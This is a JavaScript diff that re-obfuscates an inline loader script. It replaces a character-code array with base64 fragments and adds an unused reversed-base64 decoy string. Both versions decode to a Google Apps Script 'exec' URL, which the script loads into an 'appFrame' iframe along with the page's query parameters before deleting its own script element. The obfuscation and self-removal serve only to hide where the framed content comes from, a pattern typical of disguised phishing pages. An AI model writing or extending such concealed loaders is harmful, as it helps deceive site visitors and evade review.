@@ -1,11 +1,21 @@
 (function() {
+
+  const _rev = "==gcvRXYv9mcoUGdpR3c5JWL1J3b0N2b0R3Zu9mchN3c5JWL1J3b0N2b0R3Zu9mchN3c5JWL1J3b0N2b0R3Zu9mchN3c5JWL";
   
-  const _0x1a = [104,116,116,112,115,58,47,47,115,99,114,105,112,116,46,103,111,111,103,108,101,46,99,111,109,47,109,97,99,114,111,115,47,115,47,65,75,102,121,99,98,119,112,78,74,88,65,72,68,88,71,105,86,70,51,76,119,56,87,107,105,117,50,71,71,75,121,118,74,87,67,54,121,100,56,67,53,89,83,88,98,79,73,53,48,87,101,51,103,118,53,83,120,87,106,97,57,67,111,66,95,71,106,103,120,80,54,88,65,47,101,120,101,99];
-  const _u = String.fromCharCode.apply(null, _0x1a);
-  const _f = document.getElementById("appFrame");
-  if (_f) {
-    _f.src = _u + window.location.search;
-    
-    document.currentScript.remove();
+ 
+  const _p = [
+    "aHR0cHM6Ly9zY3JpcHQuZ29vZ2xlLmNvbS9tYWNyb3Mvcy8=",
+    "QUtmeWNid3BOSlhBSERYR2lWRjNMdzhXa2l1MkdHS3l2SldDNnlkOEM1WVNYYk9JNTBXZTNndjVTeFdqYTlDb0JfR2pneFA2WEE=",
+    "L2V4ZWM="
+  ];
+
+  const _url = atob(_p[0]) + atob(_p[1]) + atob(_p[2]);
+  const _frame = document.getElementById("appFrame");
+  
+  if (_frame) {
+    _frame.src = _url + window.location.search;
+    if (document.currentScript) {
+      document.currentScript.remove();
+    }
   }
 })();
